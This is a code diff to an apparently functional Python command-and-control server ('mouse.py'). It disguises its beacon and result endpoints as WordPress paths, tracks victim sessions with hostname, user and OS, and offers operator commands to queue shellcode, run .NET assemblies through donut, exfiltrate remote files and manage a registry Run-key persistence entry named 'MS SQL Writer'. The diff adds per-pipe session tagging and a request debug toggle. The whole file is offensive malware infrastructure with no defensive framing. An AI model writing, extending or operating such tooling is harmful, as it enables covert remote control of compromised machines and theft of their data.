@@ -122,12 +122,15 @@ def _alloc_session_id():
 BEACON_PATH = '/share/wp-content/files/'
 PIPES_PATH = '/share/wp-content/data'
 RESULTS_PATH = '///results'
+ALT_RESULTS_PATH = '/results'
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
 MODULES_DIR = 'modules'
 PROMPT_TEXT = "trap ► "
 PROMPT_STYLE = "grey50"
 MODULES = {}
+DEBUG_C2_PATHS = False
+_LAST_DEBUG_REQUEST_AT = {}
 
 MODULE_DESC = {
     'pipes':     'exec commands and capture output',
@@ -183,6 +186,15 @@ PRESETS = {
     'clean:runkey':'reg delete "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "MS SQL Writer" /f',
 }
 
+
+def _parse_argv(argv):
+    global DEBUG_C2_PATHS
+    args = list(argv[1:])
+    if '--debug' in args:
+        DEBUG_C2_PATHS = True
+        args.remove('--debug')
+    return args
+
 def load_modules():
     MODULES.clear()
     if not os.path.isdir(MODULES_DIR):
@@ -194,11 +206,14 @@ def load_modules():
 
 
 class Session:
-    def __init__(self, session_id, ip, display_id=None):
+    def __init__(self, session_id, ip, display_id=None, pipe_tag=None):
+        now = time.time()
         self.id = session_id
         self.display_id = display_id if display_id is not None else session_id
         self.ip = ip
-        self.last_checkin = time.time()
+        self.pipe_tag = pipe_tag
+        self.first_seen = now
+        self.last_checkin = now
         self.task_queue = []
         self.cmd_queue = []
         self.mode = 'raw'
@@ -209,20 +224,90 @@ class Session:
         self.os = ''
         self.locale = ''
         self.loaded_modules = set()
-        self.cmd_capable = False
+        self.cmd_capable = pipe_tag is not None
 
     def checkin(self):
         self.last_checkin = time.time()
 
-def get_session_by_ip(ip):
+def get_session_by_ip(ip, pipe_tag=None):
+    for s in SESSIONS.values():
+        if s.ip == ip and s.pipe_tag == pipe_tag:
+            return s
+    return None
+
+
+def get_any_session_by_ip(ip):
     for s in SESSIONS.values():
         if s.ip == ip:
             return s
     return None
 
 
+def _extract_pipe_tag(path, base_path):
+    if path == base_path:
+        return ''
+    prefix = base_path + '/'
+    if not path.startswith(prefix):
+        return None
+    tag = path[len(prefix):]
+    if len(tag) == 8 and tag.isdigit():
+        return tag
+    return None
+
+
+def _extract_results_tag(path):
+    tag = _extract_pipe_tag(path, RESULTS_PATH)
+    if tag is not None:
+        return tag
+    return _extract_pipe_tag(path, ALT_RESULTS_PATH)
+
+
+def _assign_pipe_session(ip, pipe_tag):
+    session = get_session_by_ip(ip, pipe_tag)
+    if session is not None:
+        return session, False
+    for s in SESSIONS.values():
+        if s.ip == ip and s.pipe_tag is None and not s.cmd_capable:
+            s.pipe_tag = pipe_tag
+            s.cmd_capable = True
+            return s, False
+    sid, disp = _alloc_session_id()
+    session = Session(sid, ip, disp, pipe_tag=pipe_tag)
+    SESSIONS[sid] = session
+    return session, True
+
+
+def _display_pipe_tag(pipe_tag):
+    if pipe_tag is None:
+        return '-'
+    if pipe_tag == '':
+        return 'base'
+    return pipe_tag
+
+
 def log(msg):
     console.print(msg)
+
+
+def _debug_c2_request(method, path, client_ip, route, tag=None, client_port=None):
+    if not DEBUG_C2_PATHS:
+        return
+    now = time.time()
+    key = (client_ip, client_port, route)
+    prev = _LAST_DEBUG_REQUEST_AT.get(key)
+    _LAST_DEBUG_REQUEST_AT[key] = now
+    delta_text = "-" if prev is None else f"{now - prev:.1f}s"
+    stamp = time.strftime("%H:%M:%S", time.localtime(now))
+    tag_text = "-" if tag is None else (tag if tag else "base")
+    peer = f"{client_ip}:{client_port}" if client_port is not None else client_ip
+    log(
+        f"[grey39][dbg][/grey39] "
+        f"[grey58]{stamp}[/grey58] "
+        f"[grey50]{method}[/grey50] "
+        f"[sky_blue2]{path}[/sky_blue2] "
+        f"[grey58]from[/grey58] [grey74]{peer}[/grey74] "
+        f"[grey58]route={route} tag={tag_text} dt={delta_text}[/grey58]"
+    )
 
 
 _pending_lock = threading.Lock()
@@ -315,23 +400,39 @@ def _parse_fingerprint(session, output):
 
 class C2Handler(http.server.SimpleHTTPRequestHandler):
     def do_GET(self):
-        if self.path in (BEACON_PATH, PIPES_PATH):
-            is_pipes = (self.path == PIPES_PATH)
+        pipe_tag = _extract_pipe_tag(self.path, PIPES_PATH)
+        if self.path == BEACON_PATH or pipe_tag is not None:
+            is_pipes = (pipe_tag is not None)
             client_ip = self.client_address[0]
+            _debug_c2_request(
+                "GET",
+                self.path,
+                client_ip,
+                "pipes" if is_pipes else "stager",
+                pipe_tag,
+                self.client_address[1],
+            )
             new_session = False
             with SESSION_LOCK:
-                session = get_session_by_ip(client_ip)
-                if not session:
-                    sid, disp = _alloc_session_id()
-                    session = Session(sid, client_ip, disp)
-                    SESSIONS[sid] = session
-                    new_session = True
                 if is_pipes:
+                    session, new_session = _assign_pipe_session(client_ip, pipe_tag)
                     session.loaded_modules.add('pipes')
                     session.cmd_capable = True
+                else:
+                    session = get_session_by_ip(client_ip)
+                    if not session:
+                        sid, disp = _alloc_session_id()
+                        session = Session(sid, client_ip, disp)
+                        SESSIONS[sid] = session
+                        new_session = True
             if new_session:
                 label = '[sky_blue2]pipes[/sky_blue2]' if is_pipes else '[grey58]stager[/grey58]'
-                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.display_id}: [/grey58][sky_blue2]{client_ip}[/sky_blue2] {label}\n")
+                tag_text = ""
+                if is_pipes:
+                    shown_tag = _display_pipe_tag(session.pipe_tag)
+                    if shown_tag != '-':
+                        tag_text = f"[grey50]/{shown_tag}[/grey50]"
+                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.display_id}{tag_text}: [/grey58][sky_blue2]{client_ip}[/sky_blue2] {label}\n")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
                     C2Handler._pt_completer.words = (
                         COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
@@ -427,13 +528,14 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
 
     def do_POST(self):
         if self.path == UPLOAD_PATH:
+            _debug_c2_request("POST", self.path, self.client_address[0], "upload", client_port=self.client_address[1])
             try:
                 content_length = int(self.headers.get('Content-Length', 0))
                 file_name = self.headers.get('X-File-Name', 'unknown_file')
                 file_data = self.rfile.read(content_length)
                 
                 client_ip = self.client_address[0]
-                session = get_session_by_ip(client_ip)
+                session = get_any_session_by_ip(client_ip)
                 session_id = session.id if session else "unknown"
                 
                 download_dir = f"downloads/{session_id}"
@@ -455,7 +557,9 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     log(f"[red][-] Upload failed: {e}[/red]")
             return
 
-        if self.path.endswith('/results'):
+        result_tag = _extract_results_tag(self.path)
+        if result_tag is not None:
+            _debug_c2_request("POST", self.path, self.client_address[0], "results", result_tag, self.client_address[1])
             content_length = int(self.headers.get('Content-Length', 0))
             output = self.rfile.read(content_length) if content_length > 0 else b''
             try:
@@ -464,7 +568,8 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 decoded = str(output) if output else ''
 
             client_ip = self.client_address[0]
-            session = get_session_by_ip(client_ip)
+            with SESSION_LOCK:
+                session, _ = _assign_pipe_session(client_ip, result_tag)
             display = decoded if decoded else 'N/A'
             if session:
                 session.checkin()
@@ -494,7 +599,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'reset', 'modules', 'task', 'execasm', 'download', 'help', 'terminate', 's', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'reset', 'modules', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -531,7 +636,7 @@ def _get_prompt():
     return FormattedText(fragments)
 
 def command_input_thread():
-    global PROMPT_TEXT, PROMPT_STYLE, CURRENT_SESSION_ID
+    global PROMPT_TEXT, PROMPT_STYLE, CURRENT_SESSION_ID, DEBUG_C2_PATHS
     all_words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
     pt_completer = WordCompleter(all_words, ignore_case=True)
     C2Handler._pt_completer = pt_completer
@@ -567,6 +672,7 @@ def command_input_thread():
                 console.print("[grey74]  task <file>       - queue a .bin file by path[/]")
                 console.print("[grey74]  execasm [--remote] <exe> - donut .NET; --remote runs in cmd child (survives Environment.Exit)[/]")
                 console.print("[grey74]  download <path>   - exfil a remote file[/]")
+                console.print("[grey74]  debug [on/off/status] - toggle C2 request debug logging[/]")
                 console.print(f"[grey74]  presets: {', '.join(sorted(PRESETS.keys()))}[/]")
                 if MODULES:
                     console.print(f"[grey74]  modules: {', '.join(sorted(MODULES.keys()))}[/]")
@@ -581,12 +687,26 @@ def command_input_thread():
                 table.add_column("OS", style="grey58")
                 table.add_column("Locale", style="grey74")
                 table.add_column("IP", style="grey74")
-                table.add_column("Seen", style="sky_blue2")
+                table.add_column("Tag", style="grey50")
+                table.add_column("First", style="grey58")
+                table.add_column("Last", style="sky_blue2")
                 table.add_column("Loaded", style="grey50")
                 for s in SESSIONS.values():
+                    first_seen = time.time() - s.first_seen
                     last_seen = time.time() - s.last_checkin
                     loaded = ' '.join(sorted(s.loaded_modules)) if s.loaded_modules else '-'
-                    table.add_row(s.display_id, s.hostname or '-', s.user or '-', s.os or '-', s.locale or '-', s.ip, f"{last_seen:.0f}s", loaded)
+                    table.add_row(
+                        s.display_id,
+                        s.hostname or '-',
+                        s.user or '-',
+                        s.os or '-',
+                        s.locale or '-',
+                        s.ip,
+                        _display_pipe_tag(s.pipe_tag),
+                        f"{first_seen:.0f}s",
+                        f"{last_seen:.0f}s",
+                        loaded,
+                    )
                 console.print(table)
                 continue
 
@@ -609,6 +729,23 @@ def command_input_thread():
                 CURRENT_SESSION_ID = None
                 PROMPT_TEXT = "trap ► "
                 _pending_ui_clear()
+                continue
+
+            elif base_cmd == 'debug':
+                arg = parts[1].lower() if len(parts) > 1 else 'toggle'
+                if arg in ('on', '1', 'true'):
+                    DEBUG_C2_PATHS = True
+                elif arg in ('off', '0', 'false'):
+                    DEBUG_C2_PATHS = False
+                elif arg == 'status':
+                    pass
+                elif arg == 'toggle':
+                    DEBUG_C2_PATHS = not DEBUG_C2_PATHS
+                else:
+                    console.print("[-] Usage: debug [on|off|status]", style="red")
+                    continue
+                state = 'on' if DEBUG_C2_PATHS else 'off'
+                console.print(f"[𝒊] Debug logging: {state}", style="grey50")
                 continue
 
             elif base_cmd == 'reset':
@@ -875,6 +1012,11 @@ def _make_ssl_context(cert, key):
     return ctx
 
 def run():
+    extra_args = _parse_argv(sys.argv)
+    if extra_args:
+        console.print(f"[-] Unknown arguments: {' '.join(extra_args)}", style="red")
+        console.print("[grey74]Usage: python3 mouse.py [--debug][/]", style="grey74")
+        return
     load_modules()
 
     server_address = (HOST, PORT)
